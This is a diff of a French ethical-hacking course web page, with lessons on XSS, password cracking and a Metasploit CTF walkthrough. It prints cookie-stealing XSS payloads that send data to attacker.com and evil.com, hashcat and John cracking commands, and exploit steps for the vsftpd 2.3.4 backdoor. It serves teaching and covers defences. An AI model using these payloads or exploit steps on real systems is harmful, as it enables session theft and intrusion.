+<span class="t-comment"># Les ? sont des placeholders — le moteur SQL gère l&apos;échappement</span>
+<span class="t-comment"># Même si username = &quot;admin&apos;--&quot;, c&apos;est traité comme une chaîne, pas du SQL</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🕸️ XSS — Cross-Site Scripting</h2>
+    <p>XSS permet à un attaquant d&apos;injecter du JavaScript malveillant dans une page web vue par d&apos;autres utilisateurs. Résultat : vol de cookies de session, redirection, keylogging, défacement.</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">XSS — Types et payloads</div></div>
+      <div class="term-body"><pre><code><span class="t-comment">══ XSS Réfléchi (Reflected) ══</span>
+<span class="t-comment"># La payload est dans l&apos;URL, exécutée UNE fois</span>
+http://target.com/search?q=<span class="t-err">&lt;script&gt;alert(1)&lt;/script&gt;</span>
+
+<span class="t-comment">══ XSS Stocké (Stored) — le plus dangereux ══</span>
+<span class="t-comment"># La payload est enregistrée en BDD, exécutée pour CHAQUE visiteur</span>
+<span class="t-comment"># Dans un champ commentaire :</span>
+<span class="t-err">&lt;script&gt;document.location=&apos;http://attacker.com/steal?c=&apos;+document.cookie&lt;/script&gt;</span>
+
+<span class="t-comment">══ Vol de cookie de session ══</span>
+<span class="t-err">&lt;img src=x onerror=&quot;fetch(&apos;http://evil.com/steal?c=&apos;+btoa(document.cookie))&quot;&gt;</span>
+
+<span class="t-comment">══ Protection ══</span>
+<span class="t-comment"># 1. Encoder les sorties HTML (htmlspecialchars en PHP)</span>
+echo htmlspecialchars(<span class="t-kw">$userInput</span>, ENT_QUOTES, <span class="t-str">&apos;UTF-8&apos;</span>);
+
+<span class="t-comment"># 2. Content Security Policy header</span>
+Content-Security-Policy: default-src <span class="t-str">&apos;self&apos;</span>; script-src <span class="t-str">&apos;self&apos;</span>
+
+<span class="t-comment"># 3. Flag HttpOnly sur les cookies (empêche accès JS)</span>
+Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict</code></pre></div>
+    </div>
+  </div>
+
+  <div class="quiz-box">
+    <div class="quiz-box-title">🎯 Quiz — Hacking Web</div>
+    <div class="quiz-box-sub">// Test OWASP Top 10 et injections</div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">1. Un utilisateur entre <code>&apos; OR &apos;1&apos;=&apos;1</code> dans un formulaire de login. L&apos;application le connecte en tant qu&apos;admin. Quelle vulnérabilité OWASP est exploitée ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="XSS (Cross-Site Scripting) injecte du JavaScript, pas du SQL. XSS affecte le client, SQLi affecte le serveur/BDD.">A07 — XSS (Cross-Site Scripting)</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Exact ! A03 Injection = SQL Injection. La requête WHERE username=&apos;&apos; OR &apos;1&apos;=&apos;1 retourne toujours vrai, donnant accès sans mot de passe. Solution : requêtes préparées.">A03 — Injection (SQL Injection)</button>
+        <button class="quiz-opt" data-correct="false" data-msg="Broken Access Control (IDOR) concerne l&apos;accès non autorisé à des ressources en manipulant des paramètres (ex: changer user_id=1 en user_id=2). Ici c&apos;est une injection.">A01 — Broken Access Control</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-2-0-0"></div>
+    </div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">2. Pour protéger un formulaire contre XSS, quelle fonction PHP utilises-tu sur les données affichées ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="strip_tags supprime les balises HTML mais ne protège pas contre toutes les formes de XSS. htmlspecialchars est plus complet.">strip_tags($input)</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Correct ! htmlspecialchars convertit les caractères spéciaux en entités HTML. &lt;script&gt; devient &amp;lt;script&amp;gt; — le navigateur l&apos;affiche comme texte au lieu de l&apos;exécuter.">htmlspecialchars($input, ENT_QUOTES)</button>
+        <button class="quiz-opt" data-correct="false" data-msg="addslashes échappe les guillemets mais ne protège pas contre XSS. Il est aussi insuffisant contre SQLi.">addslashes($input)</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-2-0-1"></div>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson">← Précédent</button>
+    <button class="nav-arrow primary" data-action="next-lesson">Suivant →</button>
+  </div>
+</div>
+</template>
+
+<!-- tpl-l3-0: Cryptographie -->
+<template id="tpl-l3-0">
+<div class="lesson-view">
+  <div class="lh-tag" style="background:rgba(179,71,255,.1);color:#b347ff;">Module 4 · Cryptographie</div>
+  <h1 class="lh-title">Cryptographie &amp; Cracking de Mots de Passe</h1>
+  <p class="lh-intro">La cryptographie protège les données. Le password cracking est l&apos;art de briser ces protections. Comprendre les deux faces est indispensable pour défendre ou attaquer légalement.</p>
+  <div class="lh-meta">
+    <div class="lh-meta-item">⏱ 45 min</div>
+    <div class="lh-meta-item">📖 Crypto · Hash</div>
+    <div class="lh-meta-item">🎯 Intermédiaire</div>
+    <div class="lh-meta-item">📜 CEH · Security+</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔑 Hachage vs Chiffrement</h2>
+    <div class="table-wrap">
+      <table class="compare-table">
+        <thead><tr><th>Concept</th><th>Réversible</th><th>Usage</th><th>Exemples</th></tr></thead>
+        <tbody>
+          <tr><td style="color:#ff3b3b;font-weight:700;">Hachage</td><td>❌ NON (unidirectionnel)</td><td>Stocker mots de passe, intégrité</td><td>MD5, SHA-1, SHA-256, bcrypt</td></tr>
+          <tr><td style="color:#00ff41;font-weight:700;">Chiffrement symétrique</td><td>✅ OUI (même clé)</td><td>Chiffrer données au repos</td><td>AES-256, 3DES</td></tr>
+          <tr><td style="color:#00d4ff;font-weight:700;">Chiffrement asymétrique</td><td>✅ OUI (clé pub/priv)</td><td>HTTPS, email, signature</td><td>RSA, ECC, DSA</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <div class="callout info">
+      <div class="callout-icon">🧠</div>
+      <div class="callout-body">
+        <strong>Pourquoi MD5 et SHA-1 sont obsolètes</strong>
+        <p>MD5 génère un hash de 128 bits. Des <strong>collisions</strong> ont été trouvées (deux inputs différents → même hash). SHA-1 (160 bits) est aussi cassé. Pour les mots de passe, utilise <strong>bcrypt</strong>, <strong>Argon2</strong> ou <strong>scrypt</strong> qui sont lents par design — rendant le brute force prohibitif.</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🔨 Cracking de hash avec Hashcat &amp; John</h2>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Identifier un hash</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Identifier le type de hash avec hash-identifier</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">hash-identifier</span>
+<span class="t-out">HASH: 5f4dcc3b5aa765d61d8327deb882cf99</span>
+<span class="t-success">[+] MD5</span>
+
+<span class="t-comment"># Ou avec hashid</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">hashid</span> <span class="t-arg">5f4dcc3b5aa765d61d8327deb882cf99</span>
+<span class="t-out">[+] MD5 [Hashcat Mode: 0]
+[+] MD4 [Hashcat Mode: 900]</span>
+
+<span class="t-comment"># Hashes courants et leurs modes Hashcat</span>
+0     = MD5
+100   = SHA-1
+1400  = SHA-256
+1800  = SHA-512crypt (Linux /etc/shadow)
+3200  = bcrypt
+13100 = Kerberoasting (Active Directory)</span></code></pre></div>
+    </div>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Hashcat — Attaques sur les mots de passe</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Attaque par dictionnaire (wordlist)</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m 0</span> <span class="t-arg">hash.txt rockyou.txt</span>
+<span class="t-comment"># -m 0 = mode MD5 | rockyou.txt = liste de 14M mots de passe réels</span>
+
+<span class="t-comment"># Attaque par règles (transformations)</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m 0 -r</span> <span class="t-arg">rules/best64.rule hash.txt rockyou.txt</span>
+<span class="t-comment"># best64.rule teste des variations : Password1, p@ssword, P4ssw0rd, etc.</span>
+
+<span class="t-comment"># Attaque brute force (masque)</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m 0 -a 3</span> <span class="t-arg">hash.txt</span> <span class="t-str">&quot;?u?l?l?l?d?d&quot;</span>
+<span class="t-comment"># ?u=Majuscule ?l=minuscule ?d=chiffre → Abc12</span>
+
+<span class="t-comment"># John the Ripper — alternative populaire</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">john</span> <span class="t-flag">--wordlist=</span><span class="t-arg">rockyou.txt</span> <span class="t-arg">hash.txt</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">john</span> <span class="t-flag">--show</span> <span class="t-arg">hash.txt</span>
+<span class="t-out">admin:password123:1000:1000::/home/admin:/bin/bash</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🛡️ Bonnes pratiques de stockage des mots de passe</h2>
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Implémentation correcte (Python)</div></div>
+      <div class="term-body"><pre><code><span class="t-kw">import</span> bcrypt
+
+<span class="t-comment"># Hacher un mot de passe avec bcrypt + sel automatique</span>
+<span class="t-kw">def</span> hacher_mdp(mot_de_passe: str) -&gt; bytes:
+    sel = bcrypt.gensalt(rounds=<span class="t-num">12</span>)  <span class="t-comment"># rounds=12 = ~300ms/hash</span>
+    <span class="t-kw">return</span> bcrypt.hashpw(mot_de_passe.encode(), sel)
+
+<span class="t-comment"># Vérifier un mot de passe</span>
+<span class="t-kw">def</span> verifier_mdp(mot_de_passe: str, hash_stocke: bytes) -&gt; bool:
+    <span class="t-kw">return</span> bcrypt.checkpw(mot_de_passe.encode(), hash_stocke)
+
+<span class="t-comment"># Usage</span>
+hash = hacher_mdp(<span class="t-str">&quot;MonMotDePasse123!&quot;</span>)
+<span class="t-comment"># Résultat : $2b$12$xYz... (bcrypt avec sel intégré)</span>
+
+valide = verifier_mdp(<span class="t-str">&quot;MonMotDePasse123!&quot;</span>, hash)
+<span class="t-comment"># True — même si quelqu&apos;un vole la BDD, chaque hash prend 300ms à tester</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="quiz-box">
+    <div class="quiz-box-title">🎯 Quiz — Cryptographie</div>
+    <div class="quiz-box-sub">// Teste tes connaissances en crypto et password cracking</div>
+    <div class="quiz-q">
+      <div class="quiz-q-text">1. Une base de données est volée. Les mots de passe sont stockés en MD5. L&apos;attaquant utilise rockyou.txt avec hashcat. Pourquoi est-ce rapide ?</div>
+      <div class="quiz-opts">
+        <button class="quiz-opt" data-correct="false" data-msg="Le chiffrement et le hachage sont différents. MD5 est un hash, pas un chiffrement. MD5 n&apos;est pas décrypté — il est craqué par comparaison.">MD5 est facilement décryptable car la clé est publique</button>
+        <button class="quiz-opt" data-correct="true" data-msg="Exact ! MD5 est conçu pour être RAPIDE (10 milliards de hash/seconde sur GPU). Sans sel et avec un dictionnaire, les mots de passe courants sont trouvés en secondes. bcrypt/Argon2 sont lents par design pour éviter ça.">MD5 est très rapide à calculer — milliards de hash/sec sur GPU</button>
+        <button class="quiz-opt" data-correct="false" data-msg="Les rainbow tables sont précalculées mais nécessitent du stockage. L&apos;attaque par dictionnaire avec hashcat est plus flexible et plus courante.">Les rainbow tables contiennent déjà tous les hash MD5</button>
+      </div>
+      <div class="quiz-feedback" id="qfb-3-0-0"></div>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson">← Précédent</button>
+    <button class="nav-arrow primary" data-action="next-lesson">Suivant →</button>
+  </div>
+</div>
+</template>
+
+<!-- tpl-l4-0: Projet CTF -->
+<template id="tpl-l4-0">
+<div class="lesson-view">
+  <div class="project-banner red">
+    <div class="pb-eye">✦ GRAND PROJET FINAL · CTF Guidé</div>
+    <div class="pb-title" style="color:#ff3b3b;">Operation Zero — CTF Complet de A à Z</div>
+    <div class="pb-desc">Un scénario de pentest réaliste sur un serveur fictif. Tu vas appliquer toutes les compétences : recon, scan, exploitation web, privilege escalation. Chaque étape est guidée.</div>
+    <div class="pb-pills">
+      <span class="pb-pill">🔍 Recon</span>
+      <span class="pb-pill">🗺️ Nmap</span>
+      <span class="pb-pill">💉 SQLi</span>
+      <span class="pb-pill">🐚 Shell</span>
+      <span class="pb-pill">⬆️ Privesc</span>
+      <span class="pb-pill">🏆 Root Flag</span>
+    </div>
+  </div>
+
+  <div class="lh-meta" style="margin-bottom:32px;">
+    <div class="lh-meta-item">⏱ ~4 heures</div>
+    <div class="lh-meta-item">🎯 Avancé</div>
+    <div class="lh-meta-item">🖥️ TryHackMe / VirtualBox</div>
+    <div class="lh-meta-item">📜 OSCP Style</div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">🎯 Contexte du scénario</h2>
+    <p>Tu es engagé pour tester la sécurité du serveur <code>10.10.10.50</code> (machine Metasploitable ou TryHackMe room). Tu as un <strong>accord écrit</strong>. Ton objectif : obtenir un accès root et capturer les flags <code>user.txt</code> et <code>root.txt</code>.</p>
+
+    <div class="callout tip">
+      <div class="callout-icon">🖥️</div>
+      <div class="callout-body">
+        <strong>Lab recommandé pour pratiquer légalement</strong>
+        <p>• <strong>TryHackMe</strong> (tryhackme.com) — rooms guidées parfaites pour débuter<br>
+        • <strong>HackTheBox</strong> (hackthebox.com) — machines réalistes, niveau intermédiaire/avancé<br>
+        • <strong>VirtualBox + Metasploitable 2</strong> — lab local gratuit<br>
+        • <strong>DVWA</strong> (Damn Vulnerable Web App) — web hacking en local</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">Phase 1 — Reconnaissance &amp; Scanning</h2>
+    <div class="steps">
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Découverte de la cible</div>
+          <div class="step-desc">Scanner le réseau pour confirmer que la cible est en ligne et identifier son OS.</div>
+        </div>
+      </div>
+    </div>
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Phase 1 — Recon &amp; Scan</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># 1. Vérifier que la cible est en ligne</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">ping</span> <span class="t-flag">-c 3</span> <span class="t-arg">10.10.10.50</span>
+<span class="t-success">64 bytes from 10.10.10.50: icmp_seq=1 ttl=64</span>
+
+<span class="t-comment"># 2. Scan complet — tous les ports avec détection de version</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">nmap</span> <span class="t-flag">-sV -sC -p-</span> <span class="t-arg">10.10.10.50</span> <span class="t-flag">-oN</span> <span class="t-arg">scan_initial.txt</span>
+<span class="t-out">PORT     STATE SERVICE    VERSION
+21/tcp   open  ftp        vsftpd 2.3.4   ← Vulnérable !
+22/tcp   open  ssh        OpenSSH 4.7
+80/tcp   open  http       Apache 2.2.8
+3306/tcp open  mysql      MySQL 5.0.51a</span>
+
+<span class="t-comment"># vsftpd 2.3.4 — backdoor connue (CVE-2011-2523) !</span>
+<span class="t-comment"># 3. Rechercher des exploits</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">searchsploit</span> <span class="t-arg">vsftpd 2.3.4</span>
+<span class="t-out">vsftpd 2.3.4 - Backdoor Command Execution | unix/remote/17491.rb</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">Phase 2 — Exploitation avec Metasploit</h2>
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Metasploit Framework</div></div>
+      <div class="term-body"><pre><code><span class="t-comment"># Lancer Metasploit</span>
+<span class="t-prompt">root@kali:~#</span> <span class="t-cmd">msfconsole</span>
+
+<span class="t-comment"># Chercher l&apos;exploit vsftpd</span>
+<span class="t-prompt">msf6 &gt;</span> search vsftpd
+<span class="t-out">exploit/unix/ftp/vsftpd_234_backdoor</span>
+
+<span class="t-comment"># Configurer et lancer l&apos;exploit</span>
+<span class="t-prompt">msf6 &gt;</span> use exploit/unix/ftp/vsftpd_234_backdoor
+<span class="t-prompt">msf6 exploit &gt;</span> set RHOSTS 10.10.10.50
+<span class="t-prompt">msf6 exploit &gt;</span> run
+
+<span class="t-success">[*] 10.10.10.50:21 - Banner: 220 vsFTPd 2.3.4
+[*] 10.10.10.50:21 - USER: 331 Please specify the password.
+[+] 10.10.10.50:21 - Backdoor service has been spawned, handling...
+[+] 10.10.10.50:21 - UID: uid=0(root) gid=0(root)
+[*] Found shell.
+[*] Command shell session 1 opened</span>
+
+<span class="t-comment"># Shell obtenu en tant que ROOT directement !</span>
+<span class="t-prompt">root@10.10.10.50:~#</span> cat /root/root.txt
+<span class="t-success">3f3ef188c4f3c3e4f4b3a3d3e3f3...</span>  <span class="t-comment">← Root flag capturé !</span>
+
+<span class="t-prompt">root@10.10.10.50:~#</span> cat /home/msfadmin/user.txt
+<span class="t-success">a3d3b3c3d3e3f3a3b3c3d3e3f3...</span>  <span class="t-comment">← User flag !</span></code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">Phase 3 — Rapport de Pentest</h2>
+    <p>Un pentest sans rapport n&apos;existe pas. Le rapport est le livrable final. Il doit être compréhensible par les <strong>techniciens</strong> (détails techniques) ET par les <strong>dirigeants</strong> (résumé exécutif).</p>
+
+    <div class="terminal">
+      <div class="term-bar"><div class="term-dots"><span class="td1"></span><span class="td2"></span><span class="td3"></span></div><div class="term-title">Structure d&apos;un rapport professionnel</div></div>
+      <div class="term-body"><pre><code><span class="t-comment">RAPPORT DE TEST D&apos;INTRUSION — OPERATION ZERO</span>
+<span class="t-comment">═══════════════════════════════════════════</span>
+
+<span class="t-kw">1. RÉSUMÉ EXÉCUTIF</span>
+   - Portée : 10.10.10.50 (serveur web interne)
+   - Durée  : 4 heures
+   - Résultat : CRITIQUE — accès root obtenu
+
+<span class="t-kw">2. VULNÉRABILITÉS TROUVÉES</span>
+
+   <span class="t-err">CRITIQUE</span> : vsftpd 2.3.4 Backdoor (CVE-2011-2523)
+   ├─ CVSS Score : 10.0 / 10
+   ├─ Vecteur    : Network, No Auth Required
+   ├─ Impact     : Remote Code Execution en root
+   ├─ Preuve     : [screenshot shell root]
+   └─ Remédiation: Mettre à jour vsftpd vers 3.0.x
+
+   <span class="t-amber">ÉLEVÉ</span> : MySQL sans mot de passe root (port 3306)
+   ├─ CVSS Score : 7.5 / 10
+   └─ Remédiation: Définir un mdp fort + firewall
+
+<span class="t-kw">3. RECOMMANDATIONS PRIORITAIRES</span>
+   [ ] Mettre à jour tous les services obsolètes
+   [ ] Appliquer le principe du moindre privilège
+   [ ] Activer un WAF (ModSecurity)
+   [ ] Mettre en place une surveillance des logs</code></pre></div>
+    </div>
+  </div>
+
+  <div class="section">
+    <h2 class="section-h2">✅ Checklist Projet Final</h2>
+    <ul class="checklist" id="ctf-checklist">
+      <li data-action="check"><div class="chk-box">✓</div><span>Configurer le lab (TryHackMe ou VirtualBox + Metasploitable)</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Phase 1 : Scanner la cible avec nmap -sV -sC et documenter les services</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Phase 2 : Identifier et rechercher les CVE pour chaque service vulnérable</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Phase 3 : Exploiter une vulnérabilité et obtenir un shell</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Phase 4 : Escalader les privilèges vers root si nécessaire</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Phase 5 : Capturer les flags user.txt et root.txt</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Rédiger un rapport professionnel avec screenshots et CVSS scores</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Proposer des recommandations de remédiation pour chaque vulnérabilité</span></li>
+      <li data-action="check"><div class="chk-box">✓</div><span>Partager ton write-up sur GitHub pour ton portfolio</span></li>
+    </ul>
+  </div>
+
+  <div class="callout tip">
+    <div class="callout-icon">🎉</div>
+    <div class="callout-body">
+      <strong>Félicitations — Tu es maintenant un Ethical Hacker Junior !</strong>
+      <p>Avec ces bases solides, tu peux commencer à préparer les certifications <strong>CompTIA Security+</strong>, <strong>CEH (Certified Ethical Hacker)</strong> ou t&apos;entraîner sur TryHackMe et HackTheBox pour viser l&apos;OSCP. Continue de pratiquer — le hacking s&apos;apprend en faisant.</p>
+    </div>
+  </div>
+
+  <div class="lesson-nav">
+    <button class="nav-arrow" data-action="prev-lesson">← Précédent</button>
+    <button class="nav-arrow" data-action="next-lesson" disabled>Fin du programme</button>
+  </div>
+</div>
+</template>
+
+<!-- ═══════════════════════════════════════
+     JAVASCRIPT — Global scope, defer loaded
+═══════════════════════════════════════ -->
+<script defer>
+
+/* ══ GLOBAL STATE ══ */
+var MODULES = [];
+var currentMod = null;
+var currentLes = null;
+var completed   = new Set();
+
+/* ══ BUILD MODULES (called after DOM ready) ══ */
+function buildModules() {
+  return [
+    {
+      id:'m0', icon:'🔐', color:'#ff3b3b', bg:'rgba(255,59,59,.12)',
+      title:'Fondamentaux & Réseaux',
+      desc:'CIA Triad, éthique, TCP/IP, OSI, nmap',
+      lessons:[
+        { id:'l0-0', title:"Qu'est-ce que le Hacking Éthique ?",    dur:'20 min', tpl:'tpl-l0-0' },
+        { id:'l0-1', title:'Réseaux pour Hackers — TCP/IP & OSI',    dur:'35 min', tpl:'tpl-l0-1' }
+      ]
+    },
+    {
+      id:'m1', icon:'🔍', color:'#00ff41', bg:'rgba(0,255,65,.1)',
+      title:'Reconnaissance & OSINT',
+      desc:'Google Dorks, Shodan, theHarvester, DNS',
+      lessons:[
+        { id:'l1-0', title:'Reconnaissance & OSINT',                  dur:'40 min', tpl:'tpl-l1-0' }
+      ]
+    },
+    {
+      id:'m2', icon:'🕸️', color:'#ffb800', bg:'rgba(255,184,0,.1)',
+      title:'Hacking Web — OWASP',
+      desc:'OWASP Top 10, SQLi, XSS, CSRF, Burp Suite',
+      lessons:[
+        { id:'l2-0', title:'OWASP Top 10 & Injections SQL',           dur:'50 min', tpl:'tpl-l2-0' }
+      ]
+    },
+    {
+      id:'m3', icon:'🔑', color:'#b347ff', bg:'rgba(179,71,255,.1)',
+      title:'Cryptographie & Passwords',
+      desc:'Hash, bcrypt, hashcat, john, rainbow tables',
+      lessons:[
+        { id:'l3-0', title:'Cryptographie & Cracking de Mots de Passe', dur:'45 min', tpl:'tpl-l3-0' }
+      ]
+    },
+    {
+      id:'m4', icon:'🏆', color:'#ff3b3b', bg:'rgba(255,59,59,.12)',
+      title:'Grand Projet — CTF Complet',
+      desc:'Pentest réaliste de A à Z avec rapport',
+      lessons:[
+        { id:'l4-0', title:'Operation Zero — CTF Guidé',              dur:'4 heures', tpl:'tpl-l4-0' }
+      ]
+    }
+  ];
+}
+
+/* ══ HELPERS ══ */
+function totalLessons()   { return MODULES.reduce(function(s,m){ return s + m.lessons.length; }, 0); }
+function getLessonData(mi, li) { return MODULES[mi] && MODULES[mi].lessons[li]; }
+
+/* ══ BUILD NAV ══ */
+function buildNav() {
+  var container = document.getElementById('navModules');
+  if (!container) return;
+  container.innerHTML = '';
+
+  MODULES.forEach(function(mod, mi) {
+    var wrap = document.createElement('div');
+    wrap.className = 'nav-module';
+    wrap.id = 'navmod-' + mi;
+
+    var btn = document.createElement('button');
+    btn.className = 'nav-module-btn';
+    btn.dataset.action = 'open-module';
+    btn.dataset.mi = mi;
+    btn.innerHTML =
+      '<div class="nav-module-icon" style="background:' + mod.bg + ';">' + mod.icon + '</div>' +
+      '<span>' + mod.title + '</span>';
+
+    var lessonsDiv = document.createElement('div');
+    lessonsDiv.className = 'nav-lessons';
+
+    mod.lessons.forEach(function(les, li) {
+      var lb = document.createElement('button');
+      lb.className = 'nav-lesson-btn';
+      lb.id = 'navles-' + mi + '-' + li;
+      lb.dataset.action = 'open-lesson';
+      lb.dataset.mi = mi;
+      lb.dataset.li = li;
+      lb.innerHTML = '<div class="nlb-dot"></div><span>' + les.title + '</span>';
+      lessonsDiv.appendChild(lb);
+    });
+
+    wrap.appendChild(btn);
+    wrap.appendChild(lessonsDiv);
+    container.appendChild(wrap);
+  });
+}
+
+/* ══ HOME VIEW ══ */
+function showHome() {
+  currentMod = null;
+  currentLes = null;
+  closeSidebar();
+
+  var db = document.getElementById('doneBtn');
+  if (db) db.style.display = 'none';
+
+  var bc = document.getElementById('breadcrumb');
+  if (bc) bc.innerHTML = '<strong>Accueil</strong>';
+
+  document.querySelectorAll('.nav-module-btn').forEach(function(b){ b.classList.remove('active'); });
+  document.querySelectorAll('.nav-lesson-btn').forEach(function(b){ b.classList.remove('active'); });
+
+  var total = totalLessons();
+  var done  = completed.size;
+
+  var modulesHtml = MODULES.map(function(mod, mi) {
+    var modDone = mod.lessons.filter(function(_, li){ return completed.has(mi + '-' + li); }).length;
+    var pct = mod.lessons.length ? Math.round(modDone / mod.lessons.length * 100) : 0;
+    return '<div class="module-card" data-action="open-lesson" data-mi="' + mi + '" data-li="0">' +
+      '<div class="mc-icon" style="background:' + mod.bg + ';">' + mod.icon + '</div>' +
+      '<div class="mc-body">' +
+        '<div class="mc-num">MODULE ' + (mi+1) + '</div>' +
+        '<div class="mc-title">' + mod.title + '</div>' +
+        '<div class="mc-desc">' + mod.desc + '</div>' +
+      '</div>' +
+      '<div class="mc-bar-wrap">' +
+        '<div class="mc-count">' + mod.lessons.length + ' leçon' + (mod.lessons.length > 1 ? 's' : '') + '</div>' +
+        '<div class="mc-bar"><div class="mc-fill" style="width:' + pct + '%;"></div></div>' +
+        '<div class="mc-pct">' + pct + '%</div>' +
+      '</div>' +
+    '</div>';
+  }).join('');
+
+  var vc = document.getElementById('viewContainer');
+  if (!vc) return;
+  vc.innerHTML =
+    '<div class="home-view">' +
+      '<div class="home-hero">' +
+        '<div class="home-eyebrow">&gt; root@hackmaster — Bienvenue</div>' +
+        '<h1 class="home-title">Apprends le<br><span>Hacking</span> Éthique</h1>' +
+        '<p class="home-desc">Un programme complet digne des certifications CEH, OSCP et CompTIA Security+. Des cours profonds, des labs pratiques, des quiz et un grand projet CTF final.</p>' +
+        '<div class="home-stats">' +
+          '<div><div class="stat-num">' + MODULES.length + '</div><div class="stat-lbl">Modules</div></div>' +
+          '<div><div class="stat-num">' + total + '</div><div class="stat-lbl">Leçons</div></div>' +
+          '<div><div class="stat-num">' + (done ? Math.round(done/total*100) : 0) + '%</div><div class="stat-lbl">Complété</div></div>' +
+        '</div>' +
+      '</div>' +
+      '<div class="home-section-title">📚 Programme</div>' +
+      modulesHtml +
+      '<div class="callout warning" style="margin-top:32px;">' +
+        '<div class="callout-icon">⚠️</div>' +
+        '<div class="callout-body">' +
+          '<strong>Rappel éthique et légal</strong>' +
+          '<p>Tout ce que tu apprendras ici doit être utilisé UNIQUEMENT sur des systèmes que tu possèdes ou sur lesquels tu as une autorisation écrite. Le hacking non autorisé est un crime. Utilise TryHackMe, HackTheBox, ou tes propres VMs pour pratiquer légalement.</p>' +
+        '</div>' +
+      '</div>' +
+    '</div>';
+  updateProgress();
+}
+
+/* ══ OPEN LESSON ══ */
+function openLesson(mi, li) {
+  mi = parseInt(mi, 10);
+  li = parseInt(li, 10);
+  var mod = MODULES[mi];
+  if (!mod) return;
+  var les = mod.lessons[li];
+  if (!les) return;
+
+  currentMod = mi;
+  currentLes = li;
+
+  /* Nav state */
+  document.querySelectorAll('.nav-module-btn').forEach(function(b){ b.classList.remove('active'); });
+  document.querySelectorAll('.nav-lesson-btn').forEach(function(b){ b.classList.remove('active'); });
+  document.querySelectorAll('.nav-module').forEach(function(d){ d.classList.remove('open'); });
+
+  var navMod = document.getElementById('navmod-' + mi);
+  if (navMod) { navMod.classList.add('open'); navMod.querySelector('.nav-module-btn').classList.add('active'); }
+  var navLes = document.getElementById('navles-' + mi + '-' + li);
+  if (navLes) navLes.classList.add('active');
+
+  /* Breadcrumb */
+  var bc = document.getElementById('breadcrumb');
+  if (bc) bc.innerHTML = '<span data-action="go-home" style="cursor:pointer;color:var(--text3);">' + mod.icon + ' ' + mod.title + '</span> › <strong>' + les.title + '</strong>';
+
+  /* Done button */
+  var db = document.getElementById('doneBtn');
+  if (db) {
+    db.style.display = 'flex';
+    var key = mi + '-' + li;
+    if (completed.has(key)) {
+      db.textContent = '✓ Terminé';
+      db.classList.add('done');
+    } else {
+      db.textContent = '✓ Marquer terminé';
+      db.classList.remove('done');
+    }
+  }
+
+  /* Content from template */
+  var tpl = document.getElementById(les.tpl);
+  var html = tpl ? tpl.innerHTML : '<div class="lesson-view"><p style="color:var(--text3);padding:40px;">Contenu bientôt disponible...</p></div>';
+
+  var vc = document.getElementById('viewContainer');
+  if (vc) {
+    vc.innerHTML = html;
+    vc.scrollTop = 0;
+  }
+
+  /* Update nav/prev buttons state */
+  updateNavButtons();
+  updateProgress();
+  closeSidebar();
+  updateScrollBar();
+}
+
+function updateNavButtons() {
+  if (currentMod === null) return;
+  var hasPrev = currentLes > 0 || currentMod > 0;
+  var mod = MODULES[currentMod];
